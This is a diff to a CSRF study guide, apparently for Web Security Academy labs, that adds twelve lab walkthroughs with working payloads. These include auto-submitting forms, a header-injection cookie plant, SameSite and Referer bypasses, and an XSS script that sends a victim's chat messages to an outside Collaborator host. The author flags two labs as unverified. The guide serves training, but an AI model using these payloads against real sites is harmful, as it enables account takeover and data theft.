@@ -4,7 +4,27 @@
 
 > **In plain words:** Another website makes your browser do something on a site where you are logged in.
 
-**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [Lab: no defences](#lab-no-defences) · [How the attack is delivered](#how-the-attack-is-delivered) · [Common defences](#common-defences) · [Bypassing CSRF tokens](#bypassing-csrf-tokens) · [SameSite cookies](#samesite-cookies) · [Bypassing Referer checks](#bypassing-referer-checks) · [Mitigation](#mitigation)
+You're logged in to your bank. In another tab you open a page with cute cats. While you smile at the cats, the page quietly tells your bank to do something, and your browser helpfully adds your cookies. Rude, isn't it?
+
+**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [Labs: no defences](#labs-no-defences) · [How the attack is delivered](#how-the-attack-is-delivered) · [Common defences](#common-defences) · [Labs: bypassing CSRF tokens](#labs-bypassing-csrf-tokens) · [SameSite cookies](#samesite-cookies) · [Labs: bypassing Referer checks](#labs-bypassing-referer-checks) · [Mitigation](#mitigation)
+
+<details>
+<summary><b>Jump to a lab (12)</b></summary>
+
+1. [CSRF with no defences](#lab-csrf-with-no-defences)
+2. [The check depends on the method](#lab-the-check-depends-on-the-method)
+3. [The check runs only if a token is present](#lab-the-check-runs-only-if-a-token-is-present)
+4. [The token is not tied to the session](#lab-the-token-is-not-tied-to-the-session)
+5. [The token is tied to a different cookie](#lab-the-token-is-tied-to-a-different-cookie)
+6. [The token is only copied into a cookie](#lab-the-token-is-only-copied-into-a-cookie)
+7. [Bypass Lax with method override](#lab-bypass-lax-with-method-override)
+8. [Bypass Strict with an on-site redirect](#lab-bypass-strict-with-an-on-site-redirect)
+9. [Bypass Strict through a sibling domain](#lab-bypass-strict-through-a-sibling-domain)
+10. [Bypass Lax with a newly issued cookie](#lab-bypass-lax-with-a-newly-issued-cookie)
+11. [The check runs only if the header is present](#lab-the-check-runs-only-if-the-header-is-present)
+12. [The check can be fooled](#lab-the-check-can-be-fooled)
+
+</details>
 
 ## What it is
 
@@ -20,12 +40,18 @@ The browser adds cookies to requests automatically. In a CSRF attack, a maliciou
 - Loss of trust
 - Compliance and financial problems
 
-## Lab: no defences
+## Labs: no defences
+
+### Lab: CSRF with no defences
+
+**Goal:** Change the victim's email address.
+
+**Method:** The request contains nothing secret, so any page can send it.
+
+**Steps**
 
 1. Log in and change your email address.
-2. Find the request in Burp. Right-click and choose **Engagement tools > Generate CSRF PoC**.
-3. Change the email address in the PoC.
-4. Put it on the exploit server and deliver it:
+2. Find the request in Burp. Right-click and choose **Engagement tools > Generate CSRF PoC** (Burp Professional), or write it by hand:
 
 ```html
 <form method="POST" action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email">
@@ -33,6 +59,9 @@ The browser adds cookies to requests automatically. In a CSRF attack, a maliciou
 </form>
 <script>document.forms[0].submit();</script>
 ```
+
+3. Test it on yourself, then use a different email address.
+4. Put it on the exploit server and deliver it.
 
 ## How the attack is delivered
 
@@ -47,9 +76,9 @@ The browser adds cookies to requests automatically. In a CSRF attack, a maliciou
 | SameSite cookies | The browser limits when cookies go with requests from other sites |
 | Referer check | The app checks which page sent the request. Weaker than a token |
 
-## Bypassing CSRF tokens
+## Labs: bypassing CSRF tokens
 
-A token normally travels as a hidden form field:
+A token is a secret word that travels with the form:
 
 ```http
 POST /my-account/change-email HTTP/1.1
@@ -59,27 +88,43 @@ Content-Type: application/x-www-form-urlencoded
 csrf=EXAMPLE-TOKEN&email=example@normal-website.com
 ```
 
-### 1. The check depends on the method
+In every lab, the goal is to change the victim's email address.
 
-The token is checked for `POST` but not for `GET`.
+### Lab: The check depends on the method
 
-1. Send the email change request to Repeater.
-2. Choose **Change request method**.
-3. Generate a CSRF PoC from the `GET` request and deliver it.
+**Goal:** Change the victim's email address.
 
-### 2. The check runs only if a token is present
+**Method:** The token is checked for `POST` but not for `GET`.
+
+**Steps**
+
+1. Send the email change request to Repeater and change the token. It is refused.
+2. Choose **Change request method**. The `GET` version works without a valid token.
+3. Create a CSRF page from the `GET` request and deliver it.
+
+### Lab: The check runs only if a token is present
+
+**Goal:** Change the victim's email address.
+
+**Method:** No token, no check.
+
+**Steps**
 
 1. Change the token. The request fails.
 2. Remove the whole `csrf` parameter, not just its value. The request works.
-3. Generate a PoC without the token and deliver it.
+3. Create a page without the token and deliver it.
 
-### 3. The token is not tied to the session
+### Lab: The token is not tied to the session
 
-The app accepts any token it has issued.
+**Goal:** Change the victim's email address.
 
-1. Log in as `carlos`, start an email change, copy the token and drop the request.
-2. Log in as `wiener`, start an email change and replace the token with the copied one. It works.
-3. Get a fresh token from your own account and put it in the PoC:
+**Method:** The site accepts any token it has ever issued, including yours.
+
+**Steps**
+
+1. Log in as `carlos`, start an email change, copy the token and **drop** the request.
+2. Log in as `wiener` in a private window and use that token. It works.
+3. Get a fresh token from your own account and deliver:
 
 ```html
 <form action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email" method="POST">
@@ -89,13 +134,18 @@ The app accepts any token it has issued.
 <script>document.forms[0].submit();</script>
 ```
 
-### 4. The token is tied to a different cookie
+### Lab: The token is tied to a different cookie
 
-The token matches a `csrfKey` cookie, but that cookie is not linked to the session. The attacker needs a way to set a cookie in the victim's browser.
+**Goal:** Change the victim's email address.
 
-1. From your own account, copy the `csrfKey` cookie and the `csrf` token.
+**Method:** The token matches a `csrfKey` cookie, but that cookie has nothing to do with the session. If you can plant your cookie, your token works.
+
+**Steps**
+
+1. Copy the `csrfKey` cookie and the `csrf` token from your own account.
 2. Use both in the other account's request. It works.
-3. The search feature puts your text in a `Set-Cookie` header. Use it to plant your cookie:
+3. Notice that the search feature puts your text in a `Set-Cookie` header.
+4. Use it to plant your cookie, then send the form:
 
 ```html
 <form action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email" method="POST">
@@ -105,12 +155,16 @@ The token matches a `csrfKey` cookie, but that cookie is not linked to the sessi
 <img src="https://YOUR-LAB-ID.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrfKey=YOUR-KEY%3b%20SameSite=None" onerror="document.forms[0].submit()">
 ```
 
-### 5. The token is only copied into a cookie
+### Lab: The token is only copied into a cookie
 
-This is the "double submit" method. The app only checks that the cookie and the parameter match, so any made-up value works.
+**Goal:** Change the victim's email address.
+
+**Method:** The site only checks that the cookie and the form value match. Any made-up word will do. This is called "double submit".
+
+**Steps**
 
 1. Change both values to the same text. The request is accepted.
-2. Use the search feature to plant a fake cookie:
+2. Plant a fake cookie through the search feature and deliver:
 
 ```html
 <form action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email" method="POST">
@@ -150,12 +204,16 @@ Set-Cookie: trackingId=EXAMPLE; SameSite=None; Secure
 - `None` suits cookies made for use on other sites, such as tracking cookies.
 - A session cookie with `None` is worth investigating.
 
-### Bypass Lax with a GET request
+### Lab: Bypass Lax with method override
 
-Some frameworks let a parameter such as `_method` override the real method.
+**Goal:** Change the victim's email address.
 
-1. Log in and change your email address. The request has no unpredictable token.
-2. Check the login response. No SameSite value is set, so the browser uses `Lax`.
+**Method:** `Lax` cookies travel with a `GET` page visit, and the framework lets `_method` turn that into a `POST`.
+
+**Steps**
+
+1. Log in and change your email address. The request has no token.
+2. Look at the login response. No SameSite value is set, so Chrome uses `Lax`.
 3. In Repeater, change the request to `GET`. The server allows only `POST`.
 4. Add `&_method=POST`. The server accepts it:
 
@@ -171,13 +229,17 @@ document.location = "https://YOUR-LAB-ID.web-security-academy.net/my-account/cha
 </script>
 ```
 
-### Bypass Strict with an on-site redirect
+### Lab: Bypass Strict with an on-site redirect
 
-If JavaScript on the site redirects the user, the second request comes from the site itself and includes the cookies.
+**Goal:** Change the victim's email address.
+
+**Method:** JavaScript on the site itself redirects the user, so the second request counts as same-site and carries the cookies.
+
+**Steps**
 
 1. Confirm that the email change has no token and works with `GET`.
 2. Post a comment. The confirmation page redirects you using `postId`.
-3. Change `postId` so the redirect goes to the email change:
+3. Change `postId` so that the redirect goes to the email change, and deliver:
 
 ```html
 <script>
@@ -185,37 +247,104 @@ document.location = "https://YOUR-LAB-ID.web-security-academy.net/post/comment/c
 </script>
 ```
 
-4. Deliver it to the victim.
+This doesn't work with server-side redirects, because the browser remembers that the request began on another site.
 
-This does not work with server-side redirects, because the browser remembers that the request began on another site.
+### Lab: Bypass Strict through a sibling domain
 
-### Topics still to write
+**Goal:** Read the victim's chat history and log in as them.
 
-*My notes have only headings for these:*
+**Method:** A subdomain counts as the same site. XSS there can open the chat's WebSocket with the victim's cookies.
 
-- Bypassing SameSite through vulnerable sibling domains
-- Bypassing SameSite Lax with newly issued cookies
+*This lab was not in my original notes. The steps come from general knowledge and have not been run again, so check each one as you go.*
 
-## Bypassing Referer checks
+**Steps**
 
-The `Referer` header holds the address of the page that sent the request. The name is a historic misspelling. Pages can hide or change it, so it is a weak defence.
+1. Open the live chat. Its `GET /chat` handshake has no unpredictable token.
+2. Look through the responses in Burp. A header reveals the sibling domain `cms-YOUR-LAB-ID.web-security-academy.net`.
+3. Its login page repeats the username without encoding it. This gives you XSS, and it also works with `GET`.
+4. Take this script and URL-encode all of it:
 
-### The check runs only if the header is present
+```html
+<script>
+var ws = new WebSocket('wss://YOUR-LAB-ID.web-security-academy.net/chat');
+ws.onopen = function() { ws.send("READY"); };
+ws.onmessage = function(event) {
+  fetch('https://YOUR-COLLABORATOR', {method: 'POST', mode: 'no-cors', body: event.data});
+};
+</script>
+```
 
-1. Change the `Referer`. The request fails with a 400 error.
+5. Deliver a page that sends it as the username:
+
+```html
+<script>
+document.location = "https://cms-YOUR-LAB-ID.web-security-academy.net/login?username=URL-ENCODED-SCRIPT&password=anything";
+</script>
+```
+
+6. Poll **Collaborator**. The chat contains a password. Log in with it.
+
+### Lab: Bypass Lax with a newly issued cookie
+
+**Goal:** Change the victim's email address.
+
+**Method:** When a site sets no SameSite value, Chrome lets a brand-new cookie travel with cross-site `POST` requests for two minutes. So first make the site issue a new cookie.
+
+*This lab was not in my original notes. The steps come from general knowledge and have not been run again, so check each one as you go.*
+
+**Steps**
+
+1. Log in through the social login. The session cookie has no SameSite value.
+2. See that opening `/social-login` gives you a new cookie without asking for a password.
+3. Browsers block pop-ups without a click, so this page waits for one:
+
+```html
+<form method="POST" action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email">
+  <input type="hidden" name="email" value="pwned@web-security-academy.net">
+</form>
+<p>Click anywhere on the page</p>
+<script>
+window.onclick = () => {
+  window.open('https://YOUR-LAB-ID.web-security-academy.net/social-login');
+  setTimeout(() => document.forms[0].submit(), 5000);
+};
+</script>
+```
+
+4. Deliver it.
+
+## Labs: bypassing Referer checks
+
+The `Referer` header says which page sent the request. The name is a historic misspelling. Pages can hide or change it, so it is a weak defence.
+
+### Lab: The check runs only if the header is present
+
+**Goal:** Change the victim's email address.
+
+**Method:** Tell the browser to send no `Referer` at all.
+
+**Steps**
+
+1. Change the `Referer`. The request fails.
 2. Remove the header completely. The request works.
-3. Add this line to the PoC so the browser sends no Referer:
+3. Add this line to the head of your CSRF page and deliver it:
 
 ```html
 <meta name="referrer" content="no-referrer">
 ```
 
-### The check can be fooled
+### Lab: The check can be fooled
+
+**Goal:** Change the victim's email address.
+
+**Method:** The site only looks for its own name **somewhere** in the header, so put it in your address.
 
 | Weak check | Bypass |
 |---|---|
 | Starts with the site name | `http://vulnerable-website.com.attacker-website.com/csrf-attack` |
 | Contains the site name | `http://attacker-website.com/csrf-attack?vulnerable-website.com` |
+
+**Steps**
 
 1. In Repeater, confirm that this is accepted:
 
@@ -223,13 +352,13 @@ The `Referer` header holds the address of the page that sent the request. The na
 Referer: https://arbitrary-incorrect-domain.net?YOUR-LAB-ID.web-security-academy.net
 ```
 
-2. In the PoC, place the site name in the address:
+2. In your page's script, put the site name in the address:
 
 ```javascript
 history.pushState("", "", "/?YOUR-LAB-ID.web-security-academy.net")
 ```
 
-3. On the exploit server, add this header so the full address is sent:
+3. On the exploit server, add this header so that the full address is sent:
 
 ```http
 Referrer-Policy: unsafe-url
